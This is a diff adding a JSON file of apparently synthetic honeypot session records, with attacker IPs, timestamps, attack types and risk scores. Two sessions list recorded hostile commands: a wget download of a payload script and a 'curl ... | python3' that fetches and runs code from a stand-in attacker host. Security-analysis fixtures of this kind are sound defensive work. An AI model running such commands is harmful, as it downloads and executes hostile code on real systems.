@@ -1,0 +1,53 @@
+{
+  "a1b2c3d4e5f6": {
+    "ip": "203.0.113.42",
+    "event_count": 13,
+    "start_time": "2026-04-30T08:15:32.123456Z",
+    "end_time": "2026-04-30T08:16:30.345678Z",
+    "attack_types": [
+      "Privilege_Escalation",
+      "Reconnaissance",
+      "Brute_Force",
+      "Unknown",
+      "Malware_Download"
+    ],
+    "commands": [
+      "whoami",
+      "ls -la",
+      "wget http://malware.example.com/payload.sh",
+      "sudo su"
+    ],
+    "risk_score": 51,
+    "risk_level": "High"
+  },
+  "b2c3d4e5f6g7": {
+    "ip": "198.51.100.50",
+    "event_count": 5,
+    "start_time": "2026-04-30T08:20:10.456789Z",
+    "end_time": "2026-04-30T08:20:35.890123Z",
+    "attack_types": [
+      "Brute_Force",
+      "Unknown"
+    ],
+    "commands": [],
+    "risk_score": 9,
+    "risk_level": "Low"
+  },
+  "c3d4e5f6g7h8": {
+    "ip": "192.0.2.88",
+    "event_count": 7,
+    "start_time": "2026-04-30T09:05:22.901234Z",
+    "end_time": "2026-04-30T09:06:10.567890Z",
+    "attack_types": [
+      "Malware_Download",
+      "Reconnaissance",
+      "Unknown"
+    ],
+    "commands": [
+      "id",
+      "curl http://attacker.com/c2.py | python3"
+    ],
+    "risk_score": 25,
+    "risk_level": "Medium"
+  }
+}
